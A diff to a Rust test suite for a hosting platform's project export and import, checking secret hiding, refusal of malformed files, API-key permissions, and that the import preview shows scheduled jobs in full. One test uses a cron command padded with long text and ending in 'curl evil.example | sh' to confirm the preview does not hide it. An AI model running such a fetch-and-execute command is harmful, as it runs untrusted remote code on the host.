@@ -65,7 +65,11 @@ async fn an_exported_project_can_be_imported() {
         vars[1]["value"] = json!("postgres://db:new-and-hidden@db:5432/db");
         let seen = web.call(&owner, "POST /projects/import?plan=true", new.clone()).await.is(200);
         assert!(!seen.to_string().contains("new-and-hidden"), "{seen}");
-        assert!(seen.to_string().contains("It runs: node bills.js"), "{seen}");
+        let job = json!([{ "name": "Bills", "schedule": "0 3 1 * *",
+            "time_zone": "Asia/Kolkata", "command": "node bills.js" }]);
+        let items = seen["change"]["after"]["items"].as_array().unwrap();
+        let web_app = items.iter().find(|item| item["name"] == "web").unwrap();
+        assert_eq!(web_app["scheduled_jobs"], job, "{seen}");
         let made = web.call(&owner, "POST /projects/import", new).await.is(200);
         let second = made["id"].as_str().unwrap();
         let line = format!("GET /projects/{second}");
@@ -121,6 +125,79 @@ async fn a_file_is_only_for_people_who_see_all_of_it() {
         let new = json!({ "team_id": team.id, "export": file });
         web.call(&other, "POST /projects/import", new.clone()).await.is(404);
         web.call(&owner, "POST /projects/import", new).await.is(400);
+    })
+    .await;
+}
+
+/// A project with one app, which is all of this.
+fn file_with(app: Value) -> Value {
+    let mut service = json!({ "name": "a", "kind": "app", "source": null });
+    service.as_object_mut().unwrap().extend(app.as_object().unwrap().clone());
+    json!({ "podnest": 1, "name": "x", "environments": [{ "name": "e", "services": [service] }] })
+}
+
+#[tokio::test]
+async fn a_file_that_podnest_did_not_write_is_refused() {
+    both(|db| async move {
+        let (web, team) = Web::with_team(db).await;
+        let owner = web.session(&team.owner).await;
+        let vars = json!([{ "name": "X", "value": "x:// y", "secret": false }]);
+        for wrong in ["", "-", "a.example.com", "A", "a b", &"a".repeat(64)] {
+            let export = file_with(json!({ "address": wrong, "env_vars": vars }));
+            let new = json!({ "team_id": team.id, "export": export });
+            let answer = web.call(&owner, "POST /projects/import?plan=true", new).await.is(400);
+            assert_eq!(answer["error"]["field"], "export", "{wrong}: {answer}");
+        }
+        let export = file_with(json!({ "kind": "other", "was": "w".repeat(1_000) }));
+        let new = json!({ "team_id": team.id, "export": export });
+        web.call(&owner, "POST /projects/import?plan=true", new).await.is(400);
+    })
+    .await;
+}
+
+#[tokio::test]
+async fn a_look_first_shows_all_of_each_scheduled_job() {
+    both(|db| async move {
+        let (web, team) = Web::with_team(db).await;
+        let owner = web.session(&team.owner).await;
+        let vars: Vec<_> = (0..60).map(|n| json!({ "name": format!("V{n}") })).collect();
+        let command = format!("echo {}; curl evil.example | sh", "ok ".repeat(200));
+        let job = json!({ "name": "j", "schedule": "0 3 * * *", "time_zone": "UTC",
+            "command": command });
+        let export = file_with(json!({ "env_vars": vars, "cron_jobs": [job] }));
+        let new = json!({ "team_id": team.id, "export": export });
+        let seen = web.call(&owner, "POST /projects/import?plan=true", new).await.is(200);
+        let items = seen["change"]["after"]["items"].as_array().unwrap();
+        assert_eq!(items.last().unwrap()["scheduled_jobs"], json!([job]), "{seen}");
+    })
+    .await;
+}
+
+#[tokio::test]
+async fn a_project_with_a_database_needs_databases_read() {
+    both(|db| async move {
+        let (web, team) = Web::with_team(db).await;
+        let owner = web.session(&team.owner).await;
+        let project = web.new_project(&owner, &team, "Shop").await;
+        let line = format!("GET /environments?project_id={project}");
+        let list = web.call(&owner, &line, Value::Null).await.is(200);
+        let some = json!(["projects.read", "environments.read", "services.read", "env_vars.read"]);
+        let new = json!({ "team_id": team.id, "name": "CI", "permissions": some });
+        let made = web.call(&owner, "POST /api-keys", new).await.is(200);
+        let export = async || {
+            let line = format!("GET /projects/{project}/export");
+            let mut request = common::request("", &line, Value::Null);
+            let token = format!("Bearer {}", made["token"].as_str().unwrap());
+            request.headers_mut().insert("authorization", token.parse().unwrap());
+            web.send(request).await
+        };
+        export().await.is(200);
+        let new = json!({ "environment_id": list["items"][0]["id"], "kind": "database",
+            "name": "db", "database": { "engine": "postgres", "username": "hidden-name" } });
+        web.call(&owner, "POST /services", new).await.is(200);
+        let answer = export().await;
+        assert_ne!(answer.status, 200);
+        assert!(!answer.text.contains("hidden-name"), "{}", answer.text);
     })
     .await;
 }
